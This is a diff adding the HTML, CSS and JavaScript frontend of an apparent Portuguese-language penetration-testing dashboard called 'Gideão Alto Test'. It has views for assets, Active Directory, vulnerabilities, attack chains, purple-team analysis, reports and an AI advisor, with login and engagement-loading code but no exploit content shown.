@@ -1,0 +1,1510 @@
+<!DOCTYPE html>
+<html lang="pt-BR">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Gideão Alto Test — Advanced Penetration Testing</title>
+<style>
+:root{
+  --bg0:#0a0e1a;--bg1:#111827;--bg2:#1a2332;--bg3:#1e293b;--bg4:#243044;
+  --tx0:#e2e8f0;--tx1:#94a3b8;--tx2:#64748b;
+  --red:#D2040E;--dkred:#A0080C;--ltred:#ef4444;
+  --orange:#f97316;--yellow:#eab308;--blue:#3b82f6;--green:#10b981;--muted:#6b7280;
+  --purple:#8b5cf6;--cyan:#38bdf8;
+  --glass:rgba(255,255,255,.03);--border:rgba(255,255,255,.08);--radius:8px;
+  --nUser:#3b82f6;--nComp:#10b981;--nGroup:#f59e0b;--nDC:#ef4444;--nOU:#8b5cf6;
+  --sidebar-w:230px;--topbar-h:52px;
+}
+*{margin:0;padding:0;box-sizing:border-box}
+body{font-family:'Segoe UI',system-ui,-apple-system,sans-serif;background:var(--bg0);color:var(--tx0);overflow:hidden;height:100vh}
+::-webkit-scrollbar{width:5px}::-webkit-scrollbar-track{background:transparent}::-webkit-scrollbar-thumb{background:var(--border);border-radius:3px}
+a{color:var(--cyan);text-decoration:none}
+input,select,textarea,button{font-family:inherit}
+
+/* ═══ LOGIN ═══ */
+#login-screen{position:fixed;inset:0;background:var(--bg0);z-index:9999;display:flex;align-items:center;justify-content:center;flex-direction:column}
+#login-screen.hidden{display:none}
+.login-box{background:var(--bg1);border:1px solid var(--border);border-radius:12px;padding:40px;width:380px;text-align:center}
+.login-box .logo-lg{font-size:32px;font-weight:900;letter-spacing:2px;margin-bottom:4px}
+.login-box .logo-lg span{color:var(--red)}
+.login-box .sub{color:var(--tx2);font-size:12px;margin-bottom:28px}
+.login-box input{width:100%;padding:10px 14px;background:var(--bg0);border:1px solid var(--border);border-radius:var(--radius);color:var(--tx0);font-size:14px;margin-bottom:12px;outline:none}
+.login-box input:focus{border-color:var(--red)}
+.login-box .btn-login{width:100%;padding:11px;background:var(--red);color:#fff;border:none;border-radius:var(--radius);font-size:14px;font-weight:700;cursor:pointer;transition:.2s}
+.login-box .btn-login:hover{background:var(--dkred)}
+.login-err{color:var(--ltred);font-size:12px;margin-top:8px;min-height:18px}
+
+/* ═══ APP SHELL ═══ */
+#app{display:none;height:100vh}
+#app.visible{display:flex}
+
+/* SIDEBAR */
+.sidebar{width:var(--sidebar-w);background:var(--bg1);border-right:1px solid var(--border);display:flex;flex-direction:column;flex-shrink:0;overflow:hidden}
+.sidebar .logo-area{padding:16px 18px;border-bottom:1px solid var(--border)}
+.sidebar .logo-area .brand{display:flex;align-items:baseline;gap:4px}
+.sidebar .logo-area .brand .g{font-size:18px;font-weight:900;color:var(--red);letter-spacing:1px}
+.sidebar .logo-area .brand .a{font-size:18px;font-weight:700;color:var(--tx0);letter-spacing:1px}
+.sidebar .logo-area .ver{font-size:10px;color:var(--tx2);margin-top:2px}
+.sidebar nav{flex:1;padding:8px 10px;overflow-y:auto}
+.sidebar nav .sep{font-size:10px;color:var(--tx2);text-transform:uppercase;letter-spacing:1.2px;padding:12px 10px 6px;font-weight:600}
+.nav-link{display:flex;align-items:center;gap:10px;padding:9px 12px;border-radius:var(--radius);color:var(--tx1);font-size:13px;cursor:pointer;transition:.15s;user-select:none;border:none;background:none;width:100%;text-align:left}
+.nav-link:hover{background:rgba(255,255,255,.04);color:var(--tx0)}
+.nav-link.active{background:linear-gradient(135deg,rgba(210,4,14,.12),rgba(160,8,12,.06));color:var(--red);font-weight:600;border-left:3px solid var(--red);padding-left:9px}
+.nav-link .icon{width:20px;text-align:center;font-size:15px;flex-shrink:0}
+.sidebar .foot{padding:12px 18px;font-size:10px;color:var(--tx2);border-top:1px solid var(--border)}
+
+/* MAIN */
+.main{flex:1;display:flex;flex-direction:column;overflow:hidden;min-width:0}
+
+/* TOPBAR */
+.topbar{height:var(--topbar-h);background:var(--bg1);border-bottom:1px solid var(--border);display:flex;align-items:center;justify-content:space-between;padding:0 20px;flex-shrink:0}
+.topbar .left{display:flex;align-items:center;gap:14px}
+.topbar .left h2{font-size:15px;font-weight:600}
+.topbar .right{display:flex;align-items:center;gap:12px}
+.eng-sel{background:var(--bg3);border:1px solid var(--border);border-radius:6px;color:var(--tx0);padding:5px 10px;font-size:12px;cursor:pointer}
+.eng-sel option{background:var(--bg1)}
+.topbar .user-info{font-size:12px;color:var(--tx1)}
+.topbar .btn-sm{padding:5px 12px;border-radius:6px;font-size:11px;font-weight:600;cursor:pointer;border:none;transition:.2s}
+.btn-red{background:var(--red);color:#fff}.btn-red:hover{background:var(--dkred)}
+.btn-ghost{background:transparent;color:var(--tx1);border:1px solid var(--border)}.btn-ghost:hover{color:var(--tx0);border-color:var(--tx1)}
+.btn-green{background:var(--green);color:#fff}
+.btn-blue{background:var(--blue);color:#fff}
+
+/* CONTENT */
+.content{flex:1;overflow-y:auto;padding:20px}
+.view{display:none}.view.active{display:block}
+
+/* ═══ SHARED COMPONENTS ═══ */
+.card{background:var(--bg2);border:1px solid var(--border);border-radius:var(--radius);padding:16px;margin-bottom:14px}
+.card-dark{background:var(--bg1)}
+.card h3{font-size:11px;font-weight:700;color:var(--tx2);text-transform:uppercase;letter-spacing:.8px;margin-bottom:12px}
+.card h3 .count{color:var(--tx1);font-weight:400}
+.grid-4{display:grid;grid-template-columns:repeat(4,1fr);gap:12px}
+.grid-3{display:grid;grid-template-columns:repeat(3,1fr);gap:12px}
+.grid-2{display:grid;grid-template-columns:1fr 1fr;gap:14px}
+@media(max-width:1400px){.grid-4{grid-template-columns:repeat(2,1fr)}}
+.metric{background:var(--bg3);border:1px solid var(--border);border-radius:var(--radius);padding:14px;position:relative;overflow:hidden}
+.metric .bar{position:absolute;top:0;left:0;right:0;height:3px}
+.metric .val{font-size:28px;font-weight:800;line-height:1}
+.metric .lbl{font-size:10px;color:var(--tx2);text-transform:uppercase;margin-top:4px;letter-spacing:.5px}
+.metric .sub{font-size:11px;color:var(--tx1);margin-top:2px}
+.sev-badge{display:inline-block;padding:2px 10px;border-radius:4px;font-size:10px;font-weight:700;text-transform:uppercase;color:#fff}
+.sev-critical{background:var(--ltred)}.sev-high{background:var(--orange)}.sev-medium{background:var(--yellow);color:#000}
+.sev-low{background:var(--blue)}.sev-info{background:var(--muted)}
+.empty-state{text-align:center;padding:60px 20px;color:var(--tx2)}
+.empty-state .icon{font-size:48px;margin-bottom:12px;opacity:.5}
+.empty-state p{font-size:14px}
+table{width:100%;border-collapse:collapse;font-size:13px}
+th{text-align:left;padding:8px 10px;font-size:10px;text-transform:uppercase;color:var(--tx2);border-bottom:1px solid var(--border);letter-spacing:.6px;font-weight:600}
+td{padding:8px 10px;border-bottom:1px solid rgba(255,255,255,.04)}
+tr:hover td{background:rgba(255,255,255,.02)}
+.mono{font-family:'Cascadia Code','Consolas','Courier New',monospace}
+.terminal{background:var(--bg0);border:1px solid var(--border);border-radius:var(--radius);overflow:hidden;margin:8px 0}
+.terminal .header{background:var(--bg3);padding:6px 12px;font-size:11px;color:var(--tx2);display:flex;justify-content:space-between;align-items:center}
+.terminal .body{padding:12px;font-family:'Cascadia Code','Consolas',monospace;font-size:11px;color:var(--tx1);line-height:1.6;white-space:pre-wrap;max-height:300px;overflow-y:auto}
+.terminal .cmd{color:var(--cyan)}
+.terminal .output{color:var(--tx1)}
+.terminal .success{color:var(--green)}
+.terminal .fail{color:var(--ltred)}
+.pill{display:inline-block;padding:2px 8px;border-radius:12px;font-size:10px;font-weight:600}
+.pill-green{background:rgba(16,185,129,.15);color:var(--green)}
+.pill-yellow{background:rgba(234,179,8,.15);color:var(--yellow)}
+.pill-red{background:rgba(239,68,68,.15);color:var(--ltred)}
+.pill-blue{background:rgba(59,130,246,.15);color:var(--blue)}
+.pill-muted{background:rgba(100,116,139,.15);color:var(--muted)}
+.filter-bar{display:flex;gap:6px;margin-bottom:14px;flex-wrap:wrap}
+.filter-btn{padding:5px 14px;border-radius:16px;font-size:11px;font-weight:600;cursor:pointer;border:1px solid var(--border);background:transparent;color:var(--tx1);transition:.15s}
+.filter-btn:hover{color:var(--tx0);border-color:var(--tx1)}
+.filter-btn.active{background:var(--red);color:#fff;border-color:var(--red)}
+.detail-panel{background:var(--bg1);border:1px solid var(--border);border-radius:var(--radius);padding:20px;margin-top:14px;display:none}
+.detail-panel.open{display:block}
+.detail-panel .close-btn{float:right;background:none;border:none;color:var(--tx2);cursor:pointer;font-size:18px}
+.section-title{font-size:12px;font-weight:700;color:var(--red);text-transform:uppercase;letter-spacing:1px;margin:16px 0 8px;padding-bottom:4px;border-bottom:1px solid rgba(210,4,14,.2)}
+.progress-bar{height:6px;background:var(--bg0);border-radius:3px;overflow:hidden;margin:4px 0}
+.progress-bar .fill{height:100%;border-radius:3px;transition:width .3s}
+.tag{display:inline-block;padding:1px 6px;border-radius:3px;font-size:10px;font-family:'Cascadia Code',monospace;background:rgba(255,255,255,.06);color:var(--tx1);margin:1px}
+
+/* ═══ DASHBOARD SPECIFIC ═══ */
+.risk-gauge{text-align:center;padding:20px}
+.risk-gauge svg{max-width:200px}
+.donut-chart{text-align:center;padding:10px}
+.donut-chart svg{max-width:180px}
+.donut-legend{display:flex;flex-wrap:wrap;gap:8px;justify-content:center;margin-top:10px}
+.donut-legend .item{display:flex;align-items:center;gap:4px;font-size:11px;color:var(--tx1)}
+.donut-legend .dot{width:8px;height:8px;border-radius:50%;flex-shrink:0}
+.mitre-heatmap{overflow-x:auto}
+.mitre-heatmap table{font-size:11px}
+.mitre-heatmap th{font-size:9px;text-align:center;padding:4px 6px;writing-mode:vertical-lr;min-width:36px}
+.mitre-heatmap td{text-align:center;padding:6px;font-weight:600;border-radius:4px;min-width:36px}
+.timeline-item{display:flex;gap:12px;padding:8px 0;border-bottom:1px solid rgba(255,255,255,.03)}
+.timeline-item .time{font-size:11px;color:var(--tx2);min-width:60px;font-family:'Cascadia Code',monospace}
+.timeline-item .dot{width:8px;height:8px;border-radius:50%;margin-top:5px;flex-shrink:0}
+.timeline-item .text{font-size:12px;color:var(--tx1);flex:1}
+
+/* ═══ KILLCHAIN ═══ */
+.killchain{display:flex;gap:2px;margin:12px 0}
+.kc-step{flex:1;text-align:center;padding:8px 4px;font-size:9px;text-transform:uppercase;letter-spacing:.5px;font-weight:600;border-radius:4px;background:var(--bg3);color:var(--tx2);transition:.2s;position:relative}
+.kc-step.reached{background:rgba(210,4,14,.2);color:var(--red)}
+.kc-step.active{background:var(--red);color:#fff}
+.kc-step::after{content:'';position:absolute;right:-6px;top:50%;transform:translateY(-50%);border:5px solid transparent;border-left:5px solid var(--bg3);z-index:1}
+.kc-step.reached::after{border-left-color:rgba(210,4,14,.2)}
+.kc-step.active::after{border-left-color:var(--red)}
+.kc-step:last-child::after{display:none}
+
+/* ═══ AD GRAPH ═══ */
+#ad-graph-container{width:100%;height:450px;background:var(--bg0);border:1px solid var(--border);border-radius:var(--radius);overflow:hidden;position:relative}
+#ad-graph-container svg{width:100%;height:100%}
+.ad-stats{display:grid;grid-template-columns:repeat(2,1fr);gap:8px}
+.ad-stat{background:var(--bg3);border-radius:var(--radius);padding:10px;text-align:center}
+.ad-stat .val{font-size:22px;font-weight:800}
+.ad-stat .lbl{font-size:9px;color:var(--tx2);text-transform:uppercase;letter-spacing:.5px;margin-top:2px}
+.path-finder{display:flex;gap:8px;margin:12px 0}
+.path-finder input{flex:1;background:var(--bg0);border:1px solid var(--border);border-radius:var(--radius);padding:8px 12px;color:var(--tx0);font-size:12px}
+.path-finder button{padding:8px 16px;border-radius:var(--radius);background:var(--red);color:#fff;border:none;font-weight:600;font-size:12px;cursor:pointer}
+
+/* ═══ EXPLOITATION ═══ */
+.chain-card{background:var(--bg2);border:1px solid var(--border);border-radius:var(--radius);margin-bottom:12px;overflow:hidden}
+.chain-header{padding:14px 16px;display:flex;justify-content:space-between;align-items:center;cursor:pointer;transition:.15s}
+.chain-header:hover{background:rgba(255,255,255,.02)}
+.chain-body{padding:0 16px 16px;display:none}
+.chain-body.open{display:block}
+.exploit-step{display:flex;gap:12px;padding:12px 0;border-bottom:1px solid rgba(255,255,255,.04)}
+.exploit-step .num{width:28px;height:28px;border-radius:50%;background:var(--red);color:#fff;display:flex;align-items:center;justify-content:center;font-size:11px;font-weight:700;flex-shrink:0}
+.exploit-step .content{flex:1;min-width:0}
+.exploit-step .phase{font-size:10px;color:var(--tx2);text-transform:uppercase;letter-spacing:.5px;margin-bottom:4px}
+.exploit-step .desc{font-size:12px;color:var(--tx0);margin-bottom:6px}
+
+/* ═══ PURPLE TEAM ═══ */
+.pt-progress{display:grid;grid-template-columns:repeat(3,1fr);gap:12px;margin-bottom:16px}
+.pt-box{background:var(--bg3);border-radius:var(--radius);padding:14px;text-align:center}
+.pt-box .pct{font-size:28px;font-weight:800}
+.pt-box .lbl{font-size:10px;color:var(--tx2);text-transform:uppercase;margin-top:2px}
+
+/* ═══ REPORTS ═══ */
+.report-sel{display:grid;grid-template-columns:repeat(3,1fr);gap:12px;margin-bottom:16px}
+.report-opt{background:var(--bg3);border:2px solid var(--border);border-radius:var(--radius);padding:16px;cursor:pointer;text-align:center;transition:.2s}
+.report-opt:hover{border-color:var(--tx2)}
+.report-opt.selected{border-color:var(--red);background:rgba(210,4,14,.06)}
+.report-opt .icon{font-size:28px;margin-bottom:8px}
+.report-opt .name{font-size:13px;font-weight:600}
+.report-opt .desc{font-size:11px;color:var(--tx2);margin-top:4px}
+.report-preview{background:var(--bg0);border:1px solid var(--border);border-radius:var(--radius);min-height:400px;padding:20px;overflow-y:auto;max-height:600px}
+
+/* ═══ AI ADVISOR ═══ */
+.ai-chat{display:flex;flex-direction:column;height:calc(100vh - var(--topbar-h) - 80px);max-height:600px}
+.ai-messages{flex:1;overflow-y:auto;padding:12px;display:flex;flex-direction:column;gap:10px}
+.ai-msg{max-width:80%;padding:10px 14px;border-radius:var(--radius);font-size:13px;line-height:1.5}
+.ai-msg.user{align-self:flex-end;background:var(--red);color:#fff;border-bottom-right-radius:2px}
+.ai-msg.bot{align-self:flex-start;background:var(--bg3);color:var(--tx0);border-bottom-left-radius:2px}
+.ai-input-area{display:flex;gap:8px;padding:12px;border-top:1px solid var(--border)}
+.ai-input-area input{flex:1;background:var(--bg0);border:1px solid var(--border);border-radius:var(--radius);padding:10px 14px;color:var(--tx0);font-size:13px}
+.ai-input-area button{padding:10px 20px;background:var(--red);color:#fff;border:none;border-radius:var(--radius);font-weight:600;cursor:pointer}
+.playbook-list{margin-top:12px}
+.playbook-item{background:var(--bg3);border:1px solid var(--border);border-radius:var(--radius);margin-bottom:8px;overflow:hidden}
+.playbook-header{padding:10px 14px;cursor:pointer;display:flex;justify-content:space-between;align-items:center;font-size:13px;font-weight:600}
+.playbook-header:hover{background:rgba(255,255,255,.02)}
+.playbook-body{padding:0 14px 14px;display:none;font-size:12px;color:var(--tx1);line-height:1.6}
+.playbook-body.open{display:block}
+.playbook-body code{background:var(--bg0);padding:2px 6px;border-radius:3px;font-family:'Cascadia Code',monospace;font-size:11px}
+.playbook-body pre{background:var(--bg0);padding:10px;border-radius:var(--radius);margin:6px 0;overflow-x:auto;font-size:11px;line-height:1.5}
+</style>
+</head>
+<body>
+
+<!-- ═══════════════ LOGIN SCREEN ═══════════════ -->
+<div id="login-screen">
+<div class="login-box">
+  <div class="logo-lg"><span>GIDEÃO</span> ALTO TEST</div>
+  <div class="sub">Advanced Penetration Testing Platform v2.0</div>
+  <form id="login-form" autocomplete="off">
+    <input type="text" id="login-user" placeholder="Usuário" autocomplete="username" required>
+    <input type="password" id="login-pass" placeholder="Senha" autocomplete="current-password" required>
+    <button type="submit" class="btn-login">Autenticar</button>
+  </form>
+  <div class="login-err" id="login-err"></div>
+</div>
+</div>
+
+<!-- ═══════════════ MAIN APP ═══════════════ -->
+<div id="app">
+
+<!-- SIDEBAR -->
+<aside class="sidebar">
+  <div class="logo-area">
+    <div class="brand"><span class="g">GIDEÃO</span><span class="a">ALTO TEST</span></div>
+    <div class="ver">v2.0 — SecurityFirst Red Team Platform</div>
+  </div>
+  <nav>
+    <div class="sep">Operação</div>
+    <button class="nav-link active" data-view="dashboard"><span class="icon">◉</span>Dashboard</button>
+    <button class="nav-link" data-view="assets"><span class="icon">⬡</span>Ativos</button>
+    <button class="nav-link" data-view="ad"><span class="icon">⧫</span>Active Directory</button>
+    <button class="nav-link" data-view="vulns"><span class="icon">⚠</span>Vulnerabilidades</button>
+    <div class="sep">Red Team</div>
+    <button class="nav-link" data-view="exploit"><span class="icon">⚡</span>Exploração</button>
+    <button class="nav-link" data-view="purple"><span class="icon">◈</span>Purple Team</button>
+    <div class="sep">Resultados</div>
+    <button class="nav-link" data-view="reports"><span class="icon">▤</span>Relatórios</button>
+    <button class="nav-link" data-view="ai"><span class="icon">⬢</span>AI Advisor</button>
+  </nav>
+  <div class="foot">© 2026 SecurityFirst SOC & Infra</div>
+</aside>
+
+<!-- MAIN CONTENT -->
+<div class="main">
+<header class="topbar">
+  <div class="left">
+    <h2 id="view-title">Dashboard Executivo</h2>
+  </div>
+  <div class="right">
+    <select class="eng-sel" id="eng-sel"><option value="">Selecionar Engajamento</option></select>
+    <span class="user-info" id="user-info"></span>
+    <button class="btn-sm btn-ghost" onclick="doLogout()">Sair</button>
+  </div>
+</header>
+
+<div class="content">
+
+<!-- ═══════════════ VIEW 1: DASHBOARD ═══════════════ -->
+<div class="view active" id="v-dashboard">
+  <div class="grid-4" id="dash-metrics"></div>
+  <div class="grid-2" style="margin-top:14px">
+    <div>
+      <div class="card">
+        <h3>Pontuação de Risco</h3>
+        <div class="risk-gauge" id="risk-gauge"></div>
+      </div>
+      <div class="card">
+        <h3>Distribuição de Severidade</h3>
+        <div class="donut-chart" id="sev-donut"></div>
+      </div>
+    </div>
+    <div>
+      <div class="card">
+        <h3>Kill Chain — Progresso do Ataque</h3>
+        <div class="killchain" id="killchain"></div>
+      </div>
+      <div class="card">
+        <h3>MITRE ATT&CK — Cobertura de Táticas</h3>
+        <div class="mitre-heatmap" id="mitre-heatmap"></div>
+      </div>
+      <div class="card">
+        <h3>Top 5 Achados Críticos</h3>
+        <div id="top-findings"></div>
+      </div>
+    </div>
+  </div>
+  <div class="card" style="margin-top:14px">
+    <h3>Atividade Recente</h3>
+    <div id="timeline"></div>
+  </div>
+</div>
+
+<!-- ═══════════════ VIEW 2: ASSETS ═══════════════ -->
+<div class="view" id="v-assets">
+  <div class="filter-bar" id="asset-filters">
+    <button class="filter-btn active" data-filter="all">Todos</button>
+    <button class="filter-btn" data-filter="critical">Crítico</button>
+    <button class="filter-btn" data-filter="high">Alto</button>
+    <button class="filter-btn" data-filter="medium">Médio</button>
+    <button class="filter-btn" data-filter="low">Baixo</button>
+  </div>
+  <div class="grid-4" id="asset-metrics"></div>
+  <div class="card" style="margin-top:14px">
+    <h3>Inventário de Ativos <span class="count" id="asset-count"></span></h3>
+    <table>
+      <thead><tr>
+        <th style="width:30px"></th><th>IP</th><th>Hostname</th><th>SO</th><th>Serviços</th><th>Portas</th><th>Risco</th>
+      </tr></thead>
+      <tbody id="asset-table"></tbody>
+    </table>
+  </div>
+  <div class="card" style="margin-top:14px">
+    <h3>Mapa de Rede</h3>
+    <div id="network-map" style="width:100%;height:350px;background:var(--bg0);border-radius:var(--radius);overflow:hidden"></div>
+  </div>
+</div>
+
+<!-- ═══════════════ VIEW 3: ACTIVE DIRECTORY ═══════════════ -->
+<div class="view" id="v-ad">
+  <div class="grid-2">
+    <div>
+      <div class="card">
+        <h3>Informações do Domínio</h3>
+        <div id="ad-domain-info"></div>
+      </div>
+      <div class="card">
+        <h3>Estatísticas AD</h3>
+        <div class="ad-stats" id="ad-stats-grid"></div>
+      </div>
+      <div class="card">
+        <h3>Path Finder — Caminho de Ataque</h3>
+        <div class="path-finder">
+          <input type="text" id="pf-src" placeholder="Origem (ex: user01)">
+          <input type="text" id="pf-dst" placeholder="Destino (ex: Domain Admin)">
+          <button onclick="findPath()">Buscar</button>
+        </div>
+        <div id="pf-result"></div>
+      </div>
+      <div class="card">
+        <h3>Métricas Executivas</h3>
+        <div id="ad-exec-metrics"></div>
+      </div>
+    </div>
+    <div>
+      <div class="card" style="padding:8px">
+        <h3 style="padding:8px">Grafo de Relacionamentos <span class="count">(BloodHound-style)</span></h3>
+        <div id="ad-graph-container">
+          <svg id="ad-graph"></svg>
+        </div>
+        <div style="display:flex;gap:12px;padding:8px;flex-wrap:wrap">
+          <span style="display:flex;align-items:center;gap:4px;font-size:10px;color:var(--tx2)"><span style="width:10px;height:10px;border-radius:50%;background:var(--nUser)"></span>Usuário</span>
+          <span style="display:flex;align-items:center;gap:4px;font-size:10px;color:var(--tx2)"><span style="width:10px;height:10px;border-radius:50%;background:var(--nComp)"></span>Computador</span>
+          <span style="display:flex;align-items:center;gap:4px;font-size:10px;color:var(--tx2)"><span style="width:10px;height:10px;border-radius:50%;background:var(--nGroup)"></span>Grupo</span>
+          <span style="display:flex;align-items:center;gap:4px;font-size:10px;color:var(--tx2)"><span style="width:10px;height:10px;border-radius:50%;background:var(--nDC)"></span>DC</span>
+          <span style="display:flex;align-items:center;gap:4px;font-size:10px;color:var(--tx2)"><span style="width:10px;height:10px;border-radius:50%;background:var(--nOU)"></span>OU</span>
+        </div>
+      </div>
+    </div>
+  </div>
+</div>
+
+<!-- ═══════════════ VIEW 4: VULNERABILITIES ═══════════════ -->
+<div class="view" id="v-vulns">
+  <div class="filter-bar" id="vuln-filters">
+    <button class="filter-btn active" data-sev="all">Todos</button>
+    <button class="filter-btn" data-sev="critical">Crítico</button>
+    <button class="filter-btn" data-sev="high">Alto</button>
+    <button class="filter-btn" data-sev="medium">Médio</button>
+    <button class="filter-btn" data-sev="low">Baixo</button>
+    <button class="filter-btn" data-sev="info">Info</button>
+  </div>
+  <div class="grid-4" id="vuln-metrics"></div>
+  <div class="grid-2" style="margin-top:14px">
+    <div class="card">
+      <h3>Distribuição CVSS</h3>
+      <div id="cvss-histogram" style="height:160px"></div>
+    </div>
+    <div class="card">
+      <h3>Vulnerabilidades por Host</h3>
+      <div id="vuln-host-matrix" style="max-height:160px;overflow-y:auto"></div>
+    </div>
+  </div>
+  <div class="card" style="margin-top:14px">
+    <h3>Achados <span class="count" id="vuln-count"></span></h3>
+    <table>
+      <thead><tr><th>ID</th><th>Título</th><th>Severidade</th><th>CVSS</th><th>Host</th><th>CVE</th><th>MITRE</th><th>Status</th></tr></thead>
+      <tbody id="vuln-table"></tbody>
+    </table>
+  </div>
+  <div class="detail-panel" id="vuln-detail"></div>
+</div>
+
+<!-- ═══════════════ VIEW 5: EXPLOITATION ═══════════════ -->
+<div class="view" id="v-exploit">
+  <div class="card">
+    <h3>Kill Chain — Fases Alcançadas</h3>
+    <div class="killchain" id="exploit-killchain"></div>
+  </div>
+  <div class="card" style="margin-top:14px">
+    <h3>Narrativa do Ataque</h3>
+    <div id="attack-narrative" style="font-size:13px;color:var(--tx1);line-height:1.7"></div>
+  </div>
+  <div style="margin-top:14px">
+    <h3 style="font-size:11px;font-weight:700;color:var(--tx2);text-transform:uppercase;letter-spacing:.8px;margin-bottom:12px">Cadeias de Ataque</h3>
+    <div id="attack-chains"></div>
+  </div>
+  <div class="card" style="margin-top:14px">
+    <h3>Linha do Tempo da Exploração</h3>
+    <div id="exploit-timeline"></div>
+  </div>
+</div>
+
+<!-- ═══════════════ VIEW 6: PURPLE TEAM ═══════════════ -->
+<div class="view" id="v-purple">
+  <div class="pt-progress" id="pt-progress"></div>
+  <div class="card">
+    <h3>Análise Purple Team por Achado</h3>
+    <table>
+      <thead><tr><th>ID</th><th>Achado</th><th>Correção</th><th>Mitigação</th><th>Detecção</th><th>Protocolo</th><th>Tecnologia</th></tr></thead>
+      <tbody id="pt-table"></tbody>
+    </table>
+  </div>
+  <div class="detail-panel" id="pt-detail"></div>
+</div>
+
+<!-- ═══════════════ VIEW 7: REPORTS ═══════════════ -->
+<div class="view" id="v-reports">
+  <div class="report-sel" id="report-sel">
+    <div class="report-opt selected" data-type="executive">
+      <div class="icon">▤</div>
+      <div class="name">Executivo</div>
+      <div class="desc">Visão de alto nível para a liderança</div>
+    </div>
+    <div class="report-opt" data-type="technical">
+      <div class="icon">⟨/⟩</div>
+      <div class="name">Técnico</div>
+      <div class="desc">Detalhes de exploração e evidências</div>
+    </div>
+    <div class="report-opt" data-type="full">
+      <div class="icon">▣</div>
+      <div class="name">Pentest Completo</div>
+      <div class="desc">Relatório completo modelo RHP</div>
+    </div>
+  </div>
+  <div style="display:flex;gap:12px;margin-bottom:14px">
+    <button class="btn-sm btn-red" onclick="generateReport()" style="padding:8px 20px;font-size:13px">Gerar Relatório</button>
+    <button class="btn-sm btn-ghost" onclick="downloadReport()" style="padding:8px 20px;font-size:13px">⇩ Download HTML</button>
+  </div>
+  <div class="card card-dark">
+    <div style="display:flex;justify-content:space-between;align-items:center;margin-bottom:12px">
+      <h3 style="margin:0">Preview</h3>
+      <span style="font-size:10px;color:var(--red);font-weight:700;letter-spacing:1px">DOCUMENTO CONFIDENCIAL</span>
+    </div>
+    <div class="report-preview" id="report-preview">
+      <div class="empty-state"><div class="icon">▤</div><p>Selecione um tipo e clique em "Gerar Relatório"</p></div>
+    </div>
+  </div>
+</div>
+
+<!-- ═══════════════ VIEW 8: AI ADVISOR ═══════════════ -->
+<div class="view" id="v-ai">
+  <div class="grid-2">
+    <div>
+      <div class="card" style="padding:0;overflow:hidden">
+        <div style="padding:12px 16px;border-bottom:1px solid var(--border);display:flex;justify-content:space-between;align-items:center">
+          <h3 style="margin:0">Assistente Ofensivo</h3>
+          <button class="btn-sm btn-red" onclick="aiSuggest()">⚡ Sugerir Próximos Passos</button>
+        </div>
+        <div class="ai-chat">
+          <div class="ai-messages" id="ai-messages">
+            <div class="ai-msg bot">Gideão AI pronto. Descreva o cenário ou peça orientação ofensiva para o engajamento atual.</div>
+          </div>
+          <div class="ai-input-area">
+            <input type="text" id="ai-input" placeholder="Descreva o cenário ou pergunte..." onkeydown="if(event.key==='Enter')aiSend()">
+            <button onclick="aiSend()">Enviar</button>
+          </div>
+        </div>
+      </div>
+    </div>
+    <div>
+      <div class="card">
+        <h3>Contexto do Engajamento</h3>
+        <div id="ai-context" style="font-size:12px;color:var(--tx1)"></div>
+      </div>
+      <div class="card">
+        <h3>Playbooks de Exploração</h3>
+        <div class="playbook-list" id="playbooks"></div>
+      </div>
+    </div>
+  </div>
+</div>
+
+</div><!-- /content -->
+</div><!-- /main -->
+</div><!-- /app -->
+
+<script>
+/* ═══════════════════════════════════════════════════════════════════
+   GIDEÃO ALTO TEST — Frontend Engine v2.0
+   SecurityFirst Red Team Platform
+   ═══════════════════════════════════════════════════════════════════ */
+
+const API = '/api';
+let TOKEN = localStorage.getItem('gat_token');
+let USER = localStorage.getItem('gat_user') || '';
+let EID = null; // current engagement id
+let FINDINGS = [];
+let HOSTS = [];
+let SERVICES = [];
+let AD_DATA = {};
+let TASKS = [];
+let CHAINS = [];
+
+// ── API Helper ──
+async function api(path, opts = {}) {
+  const headers = {'Content-Type':'application/json'};
+  if (TOKEN) headers['Authorization'] = 'Bearer ' + TOKEN;
+  try {
+    const r = await fetch(API + path, {...opts, headers});
+    if (r.status === 401) { doLogout(); return null; }
+    if (r.status === 404) return null;
+    if (!r.ok) return null;
+    const ct = r.headers.get('content-type') || '';
+    return ct.includes('json') ? await r.json() : await r.text();
+  } catch(e) { console.warn('API error:', path, e); return null; }
+}
+
+// ── Auth ──
+document.getElementById('login-form').addEventListener('submit', async (e) => {
+  e.preventDefault();
+  const u = document.getElementById('login-user').value;
+  const p = document.getElementById('login-pass').value;
+  const form = new URLSearchParams(); form.append('username', u); form.append('password', p);
+  try {
+    const r = await fetch(API + '/auth/login', {method:'POST', body: form});
+    if (!r.ok) { document.getElementById('login-err').textContent = 'Credenciais inválidas'; return; }
+    const d = await r.json();
+    TOKEN = d.access_token; USER = u;
+    localStorage.setItem('gat_token', TOKEN);
+    localStorage.setItem('gat_user', USER);
+    showApp();
+  } catch(e) { document.getElementById('login-err').textContent = 'Erro de conexão'; }
+});
+
+function doLogout() {
+  TOKEN = null; USER = '';
+  localStorage.removeItem('gat_token'); localStorage.removeItem('gat_user');
+  document.getElementById('login-screen').classList.remove('hidden');
+  document.getElementById('app').classList.remove('visible');
+}
+
+function showApp() {
+  document.getElementById('login-screen').classList.add('hidden');
+  document.getElementById('app').classList.add('visible');
+  document.getElementById('user-info').textContent = USER;
+  loadEngagements();
+}
+
+// ── Navigation ──
+const viewTitles = {
+  dashboard:'Dashboard Executivo', assets:'Inventário de Ativos', ad:'Active Directory',
+  vulns:'Vulnerabilidades', exploit:'Exploração', purple:'Purple Team',
+  reports:'Central de Relatórios', ai:'AI Advisor'
+};
+document.querySelectorAll('.nav-link').forEach(btn => {
+  btn.addEventListener('click', () => {
+    document.querySelectorAll('.nav-link').forEach(b => b.classList.remove('active'));
+    btn.classList.add('active');
+    const v = btn.dataset.view;
+    document.querySelectorAll('.view').forEach(el => el.classList.remove('active'));
+    document.getElementById('v-' + v).classList.add('active');
+    document.getElementById('view-title').textContent = viewTitles[v] || '';
+  });
+});
+
+// ── Engagements ──
+async function loadEngagements() {
+  const data = await api('/engagements/');
+  if (!data) return;
+  const sel = document.getElementById('eng-sel');
+  sel.innerHTML = '<option value="">Selecionar Engajamento</option>';
+  (Array.isArray(data) ? data : []).forEach(e => {
+    sel.innerHTML += `<option value="${e.id}">${e.name} (${e.client})</option>`;
+  });
+  if (data.length === 1) { sel.value = data[0].id; onEngagementChange(); }
+}
+document.getElementById('eng-sel').addEventListener('change', onEngagementChange);
